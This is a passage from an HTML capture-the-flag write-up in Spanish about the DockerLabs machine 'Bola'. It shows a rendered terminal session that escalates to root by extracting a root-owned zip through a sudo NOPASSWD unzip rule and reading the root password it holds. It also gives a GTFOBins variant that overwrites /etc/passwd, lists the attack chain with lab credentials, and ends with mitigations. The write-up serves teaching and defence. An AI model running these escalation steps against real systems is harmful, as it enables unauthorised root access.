+.terminal-3460290360-r3 { fill: #2aa198 }
+.terminal-3460290360-r4 { fill: #eee8d5;font-weight: bold }
+.terminal-3460290360-r5 { fill: #ffb000;font-weight: bold }
+.terminal-3460290360-r6 { fill: #586e75 }
+.terminal-3460290360-r7 { fill: #93a1a1 }
+.terminal-3460290360-r8 { fill: #ff5f5f;font-weight: bold }
+.terminal-3460290360-r9 { fill: #00ff87;font-weight: bold }
+    </style>
+
+    <defs>
+    <clipPath id="terminal-3460290360-clip-terminal">
+      <rect x="0" y="0" width="1145.8" height="316.2" />
+    </clipPath>
+    <clipPath id="terminal-3460290360-line-0">
+    <rect x="0" y="1.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3460290360-line-1">
+    <rect x="0" y="25.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3460290360-line-2">
+    <rect x="0" y="50.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3460290360-line-3">
+    <rect x="0" y="74.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3460290360-line-4">
+    <rect x="0" y="99.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3460290360-line-5">
+    <rect x="0" y="123.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3460290360-line-6">
+    <rect x="0" y="147.9" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3460290360-line-7">
+    <rect x="0" y="172.3" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3460290360-line-8">
+    <rect x="0" y="196.7" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3460290360-line-9">
+    <rect x="0" y="221.1" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3460290360-line-10">
+    <rect x="0" y="245.5" width="1146.8" height="24.65"/>
+            </clipPath>
+<clipPath id="terminal-3460290360-line-11">
+    <rect x="0" y="269.9" width="1146.8" height="24.65"/>
+            </clipPath>
+    </defs>
+
+    <rect fill="#292929" stroke="rgba(255,255,255,0.35)" stroke-width="1" x="1" y="1" width="1163" height="365.2" rx="8"/><text class="terminal-3460290360-title" fill="#c5c8c6" text-anchor="middle" x="581" y="27">root@bola:&#160;~&#160;—&#160;Escalada&#160;a&#160;root</text>
+            <g transform="translate(26,22)">
+            <circle cx="0" cy="0" r="7" fill="#ff5f57"/>
+            <circle cx="22" cy="0" r="7" fill="#febc2e"/>
+            <circle cx="44" cy="0" r="7" fill="#28c840"/>
+            </g>
+        
+    <g transform="translate(9, 41)" clip-path="url(#terminal-3460290360-clip-terminal)">
+    
+    <g class="terminal-3460290360-matrix">
+    <text class="terminal-3460290360-r1" x="0" y="20" textLength="170.8" clip-path="url(#terminal-3460290360-line-0)">baluadmin@bola</text><text class="terminal-3460290360-r2" x="170.8" y="20" textLength="12.2" clip-path="url(#terminal-3460290360-line-0)">:</text><text class="terminal-3460290360-r3" x="183" y="20" textLength="12.2" clip-path="url(#terminal-3460290360-line-0)">~</text><text class="terminal-3460290360-r2" x="195.2" y="20" textLength="24.4" clip-path="url(#terminal-3460290360-line-0)">$&#160;</text><text class="terminal-3460290360-r4" x="219.6" y="20" textLength="390.4" clip-path="url(#terminal-3460290360-line-0)">find&#160;/&#160;-name&#160;&#x27;*.zip&#x27;&#160;2&gt;/dev/null</text><text class="terminal-3460290360-r2" x="1146.8" y="20" textLength="12.2" clip-path="url(#terminal-3460290360-line-0)">
+</text><text class="terminal-3460290360-r5" x="0" y="44.4" textLength="280.6" clip-path="url(#terminal-3460290360-line-1)">/secretitosecretazo.zip</text><text class="terminal-3460290360-r6" x="305" y="44.4" textLength="219.6" clip-path="url(#terminal-3460290360-line-1)">(pertenece&#160;a&#160;root)</text><text class="terminal-3460290360-r2" x="1146.8" y="44.4" textLength="12.2" clip-path="url(#terminal-3460290360-line-1)">
+</text><text class="terminal-3460290360-r2" x="1146.8" y="68.8" textLength="12.2" clip-path="url(#terminal-3460290360-line-2)">
+</text><text class="terminal-3460290360-r1" x="0" y="93.2" textLength="170.8" clip-path="url(#terminal-3460290360-line-3)">baluadmin@bola</text><text class="terminal-3460290360-r2" x="170.8" y="93.2" textLength="12.2" clip-path="url(#terminal-3460290360-line-3)">:</text><text class="terminal-3460290360-r3" x="183" y="93.2" textLength="12.2" clip-path="url(#terminal-3460290360-line-3)">~</text><text class="terminal-3460290360-r2" x="195.2" y="93.2" textLength="24.4" clip-path="url(#terminal-3460290360-line-3)">$&#160;</text><text class="terminal-3460290360-r4" x="219.6" y="93.2" textLength="719.8" clip-path="url(#terminal-3460290360-line-3)">sudo&#160;/usr/bin/unzip&#160;-o&#160;/secretitosecretazo.zip&#160;-d&#160;/tmp/loot</text><text class="terminal-3460290360-r2" x="1146.8" y="93.2" textLength="12.2" clip-path="url(#terminal-3460290360-line-3)">
+</text><text class="terminal-3460290360-r7" x="0" y="117.6" textLength="500.2" clip-path="url(#terminal-3460290360-line-4)">&#160;extracting:&#160;/tmp/loot/sorpresitajiji.txt</text><text class="terminal-3460290360-r2" x="1146.8" y="117.6" textLength="12.2" clip-path="url(#terminal-3460290360-line-4)">
+</text><text class="terminal-3460290360-r1" x="0" y="142" textLength="170.8" clip-path="url(#terminal-3460290360-line-5)">baluadmin@bola</text><text class="terminal-3460290360-r2" x="170.8" y="142" textLength="12.2" clip-path="url(#terminal-3460290360-line-5)">:</text><text class="terminal-3460290360-r3" x="183" y="142" textLength="12.2" clip-path="url(#terminal-3460290360-line-5)">~</text><text class="terminal-3460290360-r2" x="195.2" y="142" textLength="24.4" clip-path="url(#terminal-3460290360-line-5)">$&#160;</text><text class="terminal-3460290360-r4" x="219.6" y="142" textLength="390.4" clip-path="url(#terminal-3460290360-line-5)">cat&#160;/tmp/loot/sorpresitajiji.txt</text><text class="terminal-3460290360-r2" x="1146.8" y="142" textLength="12.2" clip-path="url(#terminal-3460290360-line-5)">
+</text><text class="terminal-3460290360-r8" x="0" y="166.4" textLength="329.4" clip-path="url(#terminal-3460290360-line-6)">root:pedazodepasswordchaval</text><text class="terminal-3460290360-r2" x="1146.8" y="166.4" textLength="12.2" clip-path="url(#terminal-3460290360-line-6)">
+</text><text class="terminal-3460290360-r2" x="1146.8" y="190.8" textLength="12.2" clip-path="url(#terminal-3460290360-line-7)">
+</text><text class="terminal-3460290360-r1" x="0" y="215.2" textLength="170.8" clip-path="url(#terminal-3460290360-line-8)">baluadmin@bola</text><text class="terminal-3460290360-r2" x="170.8" y="215.2" textLength="12.2" clip-path="url(#terminal-3460290360-line-8)">:</text><text class="terminal-3460290360-r3" x="183" y="215.2" textLength="12.2" clip-path="url(#terminal-3460290360-line-8)">~</text><text class="terminal-3460290360-r2" x="195.2" y="215.2" textLength="24.4" clip-path="url(#terminal-3460290360-line-8)">$&#160;</text><text class="terminal-3460290360-r4" x="219.6" y="215.2" textLength="85.4" clip-path="url(#terminal-3460290360-line-8)">su&#160;root</text><text class="terminal-3460290360-r2" x="1146.8" y="215.2" textLength="12.2" clip-path="url(#terminal-3460290360-line-8)">
+</text><text class="terminal-3460290360-r7" x="0" y="239.6" textLength="122" clip-path="url(#terminal-3460290360-line-9)">Password:&#160;</text><text class="terminal-3460290360-r6" x="122" y="239.6" textLength="292.8" clip-path="url(#terminal-3460290360-line-9)">(pedazodepasswordchaval)</text><text class="terminal-3460290360-r2" x="1146.8" y="239.6" textLength="12.2" clip-path="url(#terminal-3460290360-line-9)">
+</text><text class="terminal-3460290360-r8" x="0" y="264" textLength="109.8" clip-path="url(#terminal-3460290360-line-10)">root@bola</text><text class="terminal-3460290360-r2" x="109.8" y="264" textLength="12.2" clip-path="url(#terminal-3460290360-line-10)">:</text><text class="terminal-3460290360-r3" x="122" y="264" textLength="12.2" clip-path="url(#terminal-3460290360-line-10)">~</text><text class="terminal-3460290360-r2" x="134.2" y="264" textLength="24.4" clip-path="url(#terminal-3460290360-line-10)">#&#160;</text><text class="terminal-3460290360-r4" x="158.6" y="264" textLength="170.8" clip-path="url(#terminal-3460290360-line-10)">id&#160;&amp;&amp;&#160;hostname</text><text class="terminal-3460290360-r2" x="1146.8" y="264" textLength="12.2" clip-path="url(#terminal-3460290360-line-10)">
+</text><text class="terminal-3460290360-r9" x="0" y="288.4" textLength="463.6" clip-path="url(#terminal-3460290360-line-11)">uid=0(root)&#160;gid=0(root)&#160;groups=0(root)</text><text class="terminal-3460290360-r2" x="1146.8" y="288.4" textLength="12.2" clip-path="url(#terminal-3460290360-line-11)">
+</text><text class="terminal-3460290360-r9" x="0" y="312.8" textLength="48.8" clip-path="url(#terminal-3460290360-line-12)">bola</text><text class="terminal-3460290360-r8" x="85.4" y="312.8" textLength="268.4" clip-path="url(#terminal-3460290360-line-12)">#&#160;&#160;¡ROOT&#160;CONSEGUIDO!&#160;🏴</text><text class="terminal-3460290360-r2" x="1146.8" y="312.8" textLength="12.2" clip-path="url(#terminal-3460290360-line-12)">
+</text>
+    </g>
+    </g>
+</svg></div>
+  <p class="cap">El zip esconde la contraseña de root. <code>su root</code> y <b>máquina comprometida por completo</b>.</p>
+  <div class="note"><b>Vía alternativa (GTFOBins):</b> el permiso <code>sudo unzip</code> es explotable aun sin ese zip — se puede preparar un <code>.zip</code> con un <code>/etc/passwd</code> o un <code>/etc/sudoers.d/</code> modificado y extraerlo sobre <code>/</code> con <code>sudo unzip -o payload.zip -d /</code>. Ver <a href="https://gtfobins.github.io/gtfobins/unzip/" target="_blank" rel="noopener">GTFOBins · unzip</a>.</div>
+
+  <hr>
+
+  <h2><span class="hash">+</span>Resumen de la intrusión</h2>
+  <table>
+    <thead><tr><th>Fase</th><th>Vulnerabilidad</th><th>Explotación</th></tr></thead>
+    <tbody>
+      <tr><td>Enumeración</td><td>API REST sin autenticación</td><td><code>/user/&lt;id&gt;</code> filtra 20 usuarios</td></tr>
+      <tr><td>Acceso inicial</td><td>BOLA + credencial débil</td><td><code>steven:steven</code> por SSH</td></tr>
+      <tr><td>Post-explotación</td><td>Credenciales en MySQL (MD5)</td><td>Crackeo → <code>baluadmin:estrella</code></td></tr>
+      <tr><td>Movimiento lateral</td><td>Reutilización de contraseñas</td><td><code>su baluadmin</code></td></tr>
+      <tr><td>Escalada</td><td><code>sudo NOPASSWD: unzip</code></td><td>Extracción del zip con la pass de root</td></tr>
+    </tbody>
+  </table>
+
+  <h3>Mitigaciones</h3>
+  <ul>
+    <li><b>BOLA:</b> validar en cada petición que el usuario autenticado tiene permiso sobre el objeto solicitado; evitar identificadores secuenciales predecibles.</li>
+    <li><b>Flask <code>debug=True</code></b> jamás en producción: deshabilita la consola de Werkzeug.</li>
+    <li><b>Credenciales:</b> nada de contraseña igual al usuario, ni MD5 sin sal (usar bcrypt/argon2), ni reutilizarlas entre base de datos y sistema.</li>
+    <li><b>sudo:</b> evitar reglas <code>NOPASSWD</code> sobre binarios abusables como <code>unzip</code> (GTFOBins). Mínimo privilegio.</li>
+  </ul>
+
+  <div class="foot">
+    <span>Writeup · <span class="kv">Bola</span> · DockerLabs</span>
+    <span>Julio Valcárcel · 2026</span>
+  </div>
+
+</div>
+</body>
+</html>
